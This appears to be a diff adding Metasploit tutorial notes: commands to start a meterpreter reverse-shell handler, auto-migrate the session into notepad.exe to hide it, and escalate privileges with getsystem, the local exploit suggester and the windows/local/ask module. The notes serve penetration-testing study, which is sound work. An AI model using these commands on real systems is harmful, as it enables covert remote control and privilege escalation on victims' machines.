@@ -44,6 +44,48 @@ Verify the connection
 
 Most activity involves creating a payload via msfvenom and then establishing a listener via metasploit for the "victim" device to connect back to when they execute the payload (which includes the host/port to be used).
 
+### Creating a handler on port 4444 listening on all addresses
+
+`use exploit/multi/handler`
+
+`set PAYLOAD windows/meterpreter_tcp`
+
+`set LPORT 4444`
+
+`set LHOST 0.0.0.0`
+
+To automatically migrate sessions once established to a new process (hides the CMD prompt and opens a notepad.exe process instead)
+
+`set AutoRunScript post/windows/manage/migrate`
+
+Finally, start the handler
+
+`exploit`
+
+### Meterpreter tips
+
+Once a meterpreter session has been established, post exploitation modules can be utilized (https://www.offensive-security.com/metasploit-unleashed/post-module-reference/)
+
+Generally you'll want to escalate permissions if possible (if within the meterpreter shell, simply run "getsystem")
+
+`sessions -i 1 -C getsystem`
+
+If this fails, you'll need to go through the exercise of privilege escalation. Most of these exploits can be found within "exploit/windows/local/". To help find relevant exploits, use Lester (again, if within the meterpreter shell, simply run the actual command)
+
+`sessions -i 1 -C run post/multi/recon/local_exploit_suggester`
+
+Once an exploit is identified, we can attempt to use it. For example, you can run the following within msfconsole (not meterpreter) to attempt the additional exploit on the session (we'll assume session 1)
+
+`use exploit/windows/local/ask`
+
+`set SESSION 1`
+
+`set PAYLOAD windows/meterpreter/reverse_tcp`
+
+`set LHOST 0.0.0.0`
+
+`set LPORT 4444`
+
 ### Windows "victim" example
 
 Launch the Metasploit Framework Console
